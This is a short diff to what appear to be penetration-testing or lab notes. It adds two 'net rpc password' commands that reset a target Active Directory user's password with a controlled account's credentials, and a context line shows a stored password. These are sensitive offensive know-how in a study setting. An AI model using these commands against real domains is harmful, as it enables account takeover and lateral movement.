@@ -85,6 +85,10 @@ PASS='Welcome2025!@'
 
 ![](assets/Pasted%20image%2020261228204402.png)
 
+
+net rpc password "TargetUser" "newP@ssword2022" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"
+
+net rpc password "$TUSER" "newP@ssword2022" -U "$DOMAIN"/"$USER"%"$PASS" -S "$DOMAIN$"
 ## Initial Access 
 ## Privilege Escalation 
 ## Post Exploitation 
